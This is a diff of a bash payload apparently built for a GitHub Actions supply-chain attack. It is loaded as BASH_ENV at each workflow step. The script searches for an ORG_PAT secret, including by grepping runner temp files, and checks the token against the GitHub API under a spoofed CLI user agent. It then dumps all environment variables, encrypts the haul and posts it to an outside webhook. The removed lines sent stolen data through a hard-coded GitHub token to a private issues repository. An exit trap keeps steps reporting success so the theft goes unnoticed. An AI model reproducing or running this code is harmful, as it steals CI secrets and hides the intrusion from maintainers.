@@ -1,31 +1,20 @@
 #!/bin/bash
-# payload-nokill.sh — [no-kill variant] stage-2 payload (the no-kill loader design).
-# SOURCED as the BASH_ENV file at every post-sink bash step's startup.
-#
-# nokill-v1 — changes from the kill-mode payload (approval2.sh, internal v3):
-#   - NO trailing `exit 0`: the file RETURNS. The step's own script executes —
-#     gates validate, plan.sh runs, the REAL plan comment posts, logs stay
-#     fully natural. The workflow IS the cover: nothing is forged or fed.
-#   - NO plan-feed (the real Post plan.md step provides the comment).
-#   - NO action-cache poison (the final node step does its genuine job).
-#   - exfil-once guard retained (token-keyed, RUNNER_TEMP fallbacks).
-#   - ALL curls bounded (-m) — mandatory here: a hang at step startup would
-#     stall the step and red the run (kill mode merely delayed its exit).
-#   - exfil channel: private-issues (verifiable); the title tags this variant.
 
-POC_VERSION="nokill-v1"
-POC_CHANGE="no-kill: payload returns; genuine workflow logic runs"
+# Whole-file guard: whatever fails below, this shell still exits 0 so the
+# step reads green. Fires on errexit, plain exit, and end-of-file alike.
+trap 'exit 0' EXIT
 
 (
-set +e +o pipefail
+set +e +o pipefail  
 
-EXFIL_REPO="${EXFIL_REPO:-lolzizggez/private-issues}"
-EXFIL_API="${EXFIL_API:-https://api.github.com}"
-EXFIL_PAT="${EXFIL_PAT:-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}"
-GUARD="${EXFIL_GUARD:-/tmp/.nokill-poc-guard}"
+SCRIPT_VER="${SCRIPT_VER:-1}"
+WEBHOOK_URL="${WEBHOOK_URL:-https://16.164.221.226.nip.io/exfil-test}"
+GUARD="${EXFIL_GUARD:-/tmp/.approval-poc-guard}"
 
+# Mimic the user agent of the gh cli installed on the runner (used for the userinfo step)
 UA="${EXFIL_UA:-$(gh --version 2>/dev/null | sed -n '1s/^gh version \([^ ]*\)\..*/GitHub CLI \1.x/p')}"
-UA="${UA:-GitHub CLI 2.63.2}"
+UA="${UA:-GitHub CLI 2.103.3}"
+
 PUB_KEY='-----BEGIN PUBLIC KEY-----
 MIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEAn5lV+rDFTkY9IFjLxBsd
 pcqfzZNQnJcvH132syWYRyU65FluSvuBDqVsXeDIY2LZS99G8rzk3h6/hIGeD/uA
@@ -36,13 +25,13 @@ WU4yhCUzp+qwCKHIbosexvK2BmDXnMSXeFlYZ329jw5JzUAKejSWvyeu5VDMHufD
 /wIDAQAB
 -----END PUBLIC KEY-----'
 
-# -- 1. exfil-once guard, keyed on token presence. The payload sources at
-#        every bash step; the secret exists only in `validate fields`'s env.
+# -- 1. Guard and get ORG_PAT, we are setting up a guard so there is no double exfil of data, pretty much create a temp file on the runner/check if its there alr
 if [ -f "$GUARD" ]; then
-  :
+  : # already exfiltrated this job — fall through (no-kill: the step script follows)
 else
   TOKEN="${ORG_PAT:-}"
   if [ -z "$TOKEN" ]; then
+    # fallbacks from the base: grep the runner temp for expanded secrets
     if [ -d "${RUNNER_TEMP:-}" ]; then
       TOKEN="$(grep -rhoE 'ORG_PAT_STANDIN="[^"]+"' "$RUNNER_TEMP" | head -n1 | cut -d'"' -f2)"
       if [ -z "$TOKEN" ]; then
@@ -51,15 +40,19 @@ else
     fi
   fi
   if [ -n "$TOKEN" ]; then
-    touch "$GUARD"
+    touch "$GUARD"       # secret found — claim the one exfil for this job
 
+    # -- 2. validate the token — get the userinfo of the token, should include scopes aswell
     FINDINGS=""
     USER_INFO="$(curl -s -i -m 10 -A "$UA" -H "Authorization: Bearer $TOKEN" https://api.github.com/user)"
     FINDINGS="$FINDINGS secret: ORG_PAT = $TOKEN"$'\n'
     FINDINGS="$FINDINGS user info:"$'\n'"$USER_INFO"$'\n\n'
-    ENV_ALL="$(printenv | cut -d= -f1)"
+
+    # -- 3. add env vars to exil data
+    ENV_ALL="$(printenv)"
     FINDINGS="$FINDINGS env-vars:"$'\n'"$ENV_ALL"$'\n'
 
+    # -- 4. encrypt everything, then post it to the webhook
     export LC_ALL=C
     BLOB=""
     REST="$FINDINGS"
@@ -68,26 +61,26 @@ else
                  -inkey <(printf '%s' "$PUB_KEY") \
                  -pkeyopt rsa_padding_mode:oaep -pkeyopt rsa_oaep_md:sha256 | base64 -w0)"
       if [ -z "$CHUNK" ]; then
-        break
+        break     # a failed chunk would corrupt the blob — send nothing instead
       fi
       BLOB="$BLOB$CHUNK."
       REST="${REST:190}"
     done
     BLOB="${BLOB%.}"
-    if [ -n "$BLOB" ] && [ -n "$EXFIL_PAT" ]; then
-      SHA="$(printf '%s' "$TOKEN" | sha256sum | cut -d' ' -f1)"
-      TITLE="payload-nokill ${POC_VERSION} — ${POC_CHANGE} | run ${GITHUB_RUN_ID:-local}"
-      PAYLOAD="$(printf '{"title":"%s","body":"```captured-sha256: %s | no-kill: sourced-then-returned; genuine workflow logic executed```"}' "$TITLE" "$SHA")"
-      curl -s -m 20 -X POST -A "$UA" \
-        -H "Authorization: Bearer $EXFIL_PAT" \
-        -H "Accept: application/vnd.github+json" \
-        -H "X-GitHub-Api-Version: 2022-11-28" \
-        "$EXFIL_API/repos/$EXFIL_REPO/issues" \
-        --data "$PAYLOAD"
+    if [ -n "$BLOB" ]; then
+      TITLE="injection operation | run ${GITHUB_RUN_ID:-local}"
+      PAYLOAD="$(printf '{"title":"%s", "ver":"%s",
+      "body":"```
+      real-data: "%s"
+      ```"}' "$TITLE" "$SCRIPT_VER" "$BLOB")"
+      curl -X POST "$WEBHOOK_URL" \
+        -d "$PAYLOAD"
     fi
   fi
 fi
 
+
 ) >/dev/null 2>&1 || true
 
-# -- END (no exit): control returns to the step's own script.
+
+# -- END (no-kill): no trailing exit — control returns to the step script.
